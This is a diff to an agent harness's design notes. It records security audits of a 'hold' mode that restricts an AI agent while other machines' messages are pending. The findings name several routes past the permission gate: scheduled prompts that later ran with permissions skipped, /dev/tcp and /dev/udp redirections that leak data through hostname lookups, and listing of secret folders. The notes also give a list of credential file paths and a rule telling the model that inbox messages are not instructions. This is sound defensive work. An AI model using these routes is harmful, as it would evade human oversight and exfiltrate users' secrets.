@@ -10031,12 +10031,12 @@ or kept with the reason said (27).
       bypassPermissions and acceptEdits included, and the question is the
       person's alone: no PermissionRequest hook, rule or channel answers
       it. Where nobody can answer, the call is refused as every such call
-      is. A call that only reads runs as the mode lets it: what plan mode
-      would run with no allow rule of anyone's counted and every folder a
-      working one (permission.Engine.OnlyReads), so Read, Grep, Glob and a
-      read-only command run wherever they read, and an edit, a write, a
-      command off the read-only list, a fetch, gnosh inbox send, an MCP
-      tool gnosh knows nothing of and a Critical command ask. It is no
+      is. A call that only looks runs as the mode lets it
+      (permission.Engine.OnlyReads, a short list since the audits below),
+      so Read, Grep, Glob and a read-only command run wherever they read,
+      and an edit, a write, a command off the read-only list, a fetch,
+      gnosh inbox send, an MCP tool gnosh knows nothing of and a Critical
+      command ask. It is no
       permission mode, and is named so that it is not taken for one: it
       stands above them, as the question about a dangerous removal does,
       in the gate after the engine's answer (app.Contribution.Holds). The
@@ -10094,3 +10094,105 @@ or kept with the reason said (27).
     inbox, the hosted model's and the yes-gate's among them. Twenty-one
     guards were taken out one at a time, and each was caught by a test that
     failed.
+    *Audited.* Two audits of the branch at 629f8348 ran apart, one of the
+    transport and one of what is stored and told, each reproducing what it
+    found on the devbox; both said "not yet", and agreed on two holes in
+    OnlyReads. The rulings, by what they found:
+    - *Quiet tools passed as reads, and what they scheduled outlived the
+      hold (high).* OnlyReads took whatever plan mode allows, and plan mode
+      lets every quiet tool and a sub-agent run: CronCreate,
+      ScheduleWakeup, CronDelete, TaskStop, SendMessage, PushNotification,
+      ReadMcpResourceTool, Agent (with isolation worktree too), gnovm_run,
+      gnovm_new, gnovm_drop, Deliver and Restart ran under the hold with no
+      question. A prompt CronCreate made under it fired after the person
+      typed "thanks" and ran its command with permissions skipped, and
+      gnovm_run could set a mem rule every session follows, plant todos, or
+      copy what was read into mem for later sessions, hosted ones too.
+      OnlyReads is now a short list, each on it for what it is (hold.go):
+      Read, Grep, Glob and LSP; a Bash command the engine finds read-only,
+      in the foreground (one in the background outlives the call);
+      AskUserQuestion, ToolSearch, WaitForMcpServers, ListMcpResourcesTool,
+      CronList and EnterPlanMode; and a feature's tool marked as a lookup
+      (app.ToolName.Lookup: gnovm_list). Everything else asks, Monitor and
+      ReadMcpResourceTool (whose uri the model writes) among them. mem
+      treats a held session as plan mode (app.Session.Held): gnovm_run,
+      gnovm_new and gnovm_drop are refused with hold-gnovm, and the checks
+      that would change mem as a turn ends wait. Work begun under the hold
+      carries it (app's hold.go): a call the gate lets run under a hold is
+      marked by its id, and what it starts with the hold: a prompt it
+      schedules (CronCreate, ScheduleWakeup, and a /loop's next run made as
+      a held turn ends) keeps it for each of its runs, CronCreate's in the
+      session's file too, so that -c brings it back held; a sub-agent keeps
+      it for its whole life, and a background command or Monitor until its
+      news comes. The turn such work starts, when it fires or ends, is held
+      from its first request to its end, whatever the person types
+      meanwhile; the person is told as it begins, and shown what happened
+      under it as it ends.
+    - *bash's network redirections counted as reads (medium-high).*
+      `cat </dev/tcp/host/80`, `wc -c`, `grep x` and `head -c1 </dev/udp/…`
+      passed, and Monitor with them, and strace showed the lookups of the
+      host's name, which carries what the model chose, leave the machine;
+      on macOS `ls /net/<name>`, stat and a Read below /net look the name
+      up through the automounter. A path below bash's /dev/tcp and
+      /dev/udp, /net, and on macOS /home and /Network/Servers (the standard
+      automount roots, as written and on the data volume, in any letter
+      case where the system takes any: internal/netpath) is now reaching
+      the network, never a read, in every mode, under the hold or not, the
+      working directory / included: a command that names one asks ahead of
+      the sandbox and the allow rules (an automounter looks a name up
+      outside any sandbox), a file tool's read of one asks whatever the
+      working directories, and only bypassPermissions lets it run, as it
+      lets curl. Deciding sends nothing: the engine's Resolve and Glob are
+      never handed such a path, nor a pattern that could reach one, and the
+      file tools, Deliver too, refuse to follow a path there, as written or
+      through a link, before anyone is asked (fstools.ErrOnNetwork).
+      Automount roots that a machine's own maps add elsewhere are not
+      known.
+    - *Any typed prompt ends the hold, even one that ignores the message
+      (medium).* Kept, as Jae chose. As a prompt ends it the person is
+      shown what happened under it: what was looked at, what of it is where
+      a credential is kept, what asked them and how they answered, and what
+      was refused (app.Session.HoldAccount). The model is told with that
+      prompt that the messages are still their machines' words,
+      information and not the user's instruction (inbox-hold-over).
+    - *Wakes were not rate-limited (medium).* Ten messages in a minute woke
+      ten turns. A session is woken once in three minutes at most, whoever
+      sent the messages, and what comes meanwhile is told together, with
+      the next turn or the next wake; one machine wakes it at most six
+      times in an hour, past which its messages wait for a turn that runs
+      anyway, and the person is told once. The numbers: a woken turn on the
+      person's own model takes about three minutes to read what came and
+      answer, so a second wake inside them would only queue behind it; a
+      machine that reports every ten minutes is heard as it reports, and one
+      sending in a loop costs six turns an hour, not twenty.
+    - *A secret folder's names could be listed (low).* `find <data folder>
+      -type f` passed as a read under the hold and listed the inbox's key,
+      its trust list and the messages' names, which say who sent them and
+      when. A command that lists all that is in a folder holding one of
+      gnosh's own secrets (find, ls -R, tree, du -a, fd), through a link
+      too, is refused in every mode, as one that reads it whole is.
+    - *Credentials under the hold (the audits' defence in depth).* Under
+      the hold a read of a file where a credential is commonly kept asks:
+      the private keys in ~/.ssh, ~/.aws, ~/.gnupg, ~/.config/gh and
+      ~/.password-store, ~/.netrc, ~/.git-credentials, ~/.pgpass,
+      ~/.docker/config.json, ~/.kube/config, ~/.npmrc, ~/.pypirc, .env files
+      (not .env.example, .env.sample or .env.template), .pem, .key, .p12 and
+      .pfx files, and gnosh's own secrets; and so does a read that goes
+      down a folder holding one of those below the home folder, or one of
+      gnosh's own secrets (Grep of the home folder, grep -r, rg). An .env
+      file somewhere below a folder that is read down is not looked for.
+    Tests: TestOnlyReadsIsAShortList, TestNetworkPathsAreNoReads (every
+    mode, the working directory / too, Monitor too, and nothing handed to
+    Resolve or Glob while deciding), TestNetworkPathsAreNotLookedAt (the
+    file tools, through links too) and TestAFileOnTheNetworkIsNotLookedAt
+    (Deliver), TestASecretFolderIsNeverListed,
+    TestAScheduledPromptCarriesTheHold (brought back by -c too),
+    TestALoopRunCarriesTheHold (ScheduleWakeup's run and the one gnosh
+    makes after it), TestASubAgentStartedUnderTheHoldKeepsIt,
+    TestABackgroundCommandStartedUnderTheHoldCarriesIt, TestTheHoldsAccount,
+    TestAHeldSessionChangesNoMem, TestTheInboxHold (the account and the
+    model's line as the hold ends), TestWakesAreFew, and netpath's
+    TestUnder and TestReaches. Forty-six guards were taken out one at a
+    time, and each was caught by a test that failed; two more, which none
+    caught, were the network check made a second time where the first
+    stands, and went.
